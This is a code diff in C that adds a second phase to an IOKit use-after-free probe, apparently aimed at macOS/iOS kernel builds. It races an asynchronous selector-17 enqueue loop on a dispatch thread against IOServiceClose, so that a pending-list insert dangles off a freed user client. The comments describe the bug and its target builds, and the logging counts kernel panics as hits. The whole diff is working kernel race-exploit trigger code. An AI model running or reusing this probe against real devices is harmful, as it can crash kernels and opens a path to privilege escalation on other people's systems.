@@ -3425,6 +3425,52 @@ static void iosf_uaf_probe(void)
     }
     printf("[i] iosf: done iters=%d - PANIC=hit\n", done);
     sum_line("iosf: registry UAF done iters=%d - PANIC=hit", done);
+
+    // phase 2 (duper-cves §4): pending-list teardown race. sel17 async
+    // enqueues a pending item on the uc; IOServiceClose teardown unlinks
+    // the list. On 27.0-style builds an insert landing after the unlink
+    // pass dangles off the freed uc. Hammer close mid-storm.
+    static volatile int iosf2_stop;
+    static volatile io_connect_t iosf2_conn;
+    static volatile unsigned long iosf2_calls, iosf2_closes;
+    iosf2_stop = 0; iosf2_calls = iosf2_closes = 0;
+
+    for (int it = 0; it < 400 && !iosf2_stop; it++) {
+        io_connect_t cc = MACH_PORT_NULL;
+        if (IOServiceOpen(svc, mach_task_self(), 0, &cc)
+            != KERN_SUCCESS) break;
+        mach_port_t w = MACH_PORT_NULL;
+        mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &w);
+        iosf2_conn = cc;
+        // storm thread: async sel17 enqueue loop on this conn
+        // (runs on a detached pthread; conn closed underneath it)
+        // implement inline via a tiny block thread
+        __block int stop = 0;
+        __block unsigned long calls = 0;
+        dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            while (!stop) {
+                io_connect_t c = iosf2_conn;
+                if (c != MACH_PORT_NULL) {
+                    iosf_reg_async(c, w);
+                    __sync_fetch_and_add(&calls, 1);
+                }
+            }
+        });
+        usleep(50 + (it % 40) * 25);   // let storm build
+        IOServiceClose(cc);           // teardown mid-flight
+        __sync_fetch_and_add(&iosf2_closes, 1);
+        iosf2_calls += calls;
+        stop = 1;
+        usleep(200);                   // let stragglers drain
+        mach_port_mod_refs(mach_task_self(), w, MACH_PORT_RIGHT_RECEIVE, -1);
+        if ((it % 80) == 79)
+            sum_line("iosf2: it=%d calls=%lu closes=%lu", it + 1,
+                     iosf2_calls, iosf2_closes);
+    }
+    iosf2_stop = 1;
+    usleep(300000);
+    sum_line("iosf2: close-race done calls=%lu closes=%lu - PANIC=hit",
+             iosf2_calls, iosf2_closes);
     IOObjectRelease(svc);
 }
 
